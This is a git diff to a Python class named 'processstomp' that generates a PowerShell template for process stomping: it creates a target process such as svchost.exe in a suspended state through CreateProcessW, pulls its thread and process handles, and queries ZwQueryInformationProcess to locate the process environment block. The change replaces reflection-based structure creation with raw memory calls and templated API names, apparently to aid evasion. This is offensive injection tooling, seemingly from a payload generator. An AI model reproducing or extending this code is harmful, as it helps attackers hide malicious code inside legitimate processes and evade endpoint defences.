@@ -19,19 +19,18 @@ class processstomp:
         return Template("""
     {transformers}
 
-    $startupInformationType =  $assemblies | Get-Type 'System.dll' 'Microsoft.Win32.NativeMethods+STARTUPINFO'
-    $processInformationType =  $assemblies | Get-Type 'System.dll' 'Microsoft.Win32.SafeNativeMethods+PROCESS_INFORMATION'
-    # Instantiate the required structures for CreateProcess and use them to launch svchost.exe
-    $startupInformation = $startupInformationType.GetConstructors().Invoke($null)
-    $processInformation = $processInformationType.GetConstructors().Invoke($null)
-    $CreateProcess = $nativeMethodsType.GetMethod("CreateProcess")
-    $cmd = [System.Text.StringBuilder]::new("$target")
-    $result = $CreateProcess.Invoke($null, @($null, $cmd, $null, $null, $false, 0x4, [IntPtr]::Zero, $null, $startupInformation, $processInformation))
+    $startupInformation = [System.Runtime.InteropServices.Marshal]::AllocHGlobal(104)
+    $processInformation = [System.Runtime.InteropServices.Marshal]::AllocHGlobal(24)
+    {RtlZeroMemory}($startupInformation, 104)
+    {RtlZeroMemory}($processInformation, 24)
+    [System.Runtime.InteropServices.Marshal]::WriteInt32($startupInformation, 104)
+    $cmd = [System.Runtime.InteropServices.Marshal]::StringToHGlobalUni("$target")
+    $result = {CreateProcessW}([IntPtr]::Zero, $cmd, [IntPtr]::Zero, [IntPtr]::Zero, $false, 0x4, [IntPtr]::Zero, [IntPtr]::Zero, $startupInformation, $processInformation)
 
     # Obtain the required handles from the PROCESS_INFORMATION structure
-    $hThread = $processInformation.hThread
-    $hProcess = $processInformation.hProcess
-
+    $hThread = [System.Runtime.InteropServices.Marshal]::ReadIntPtr($processInformation, 8)
+    $hProcess = [System.Runtime.InteropServices.Marshal]::ReadIntPtr($processInformation)   
+    
     # Create a buffer to hold the PROCESS_BASIC_INFORMATION structure and call ZwQueryInformationProcess
     $processBasicInformation = [System.Byte[]]::CreateInstance([System.Byte], 48)
     $result = {ZwQueryInformationProcess}($hProcess, 0, $processBasicInformation, $processBasicInformation.Length, 0)
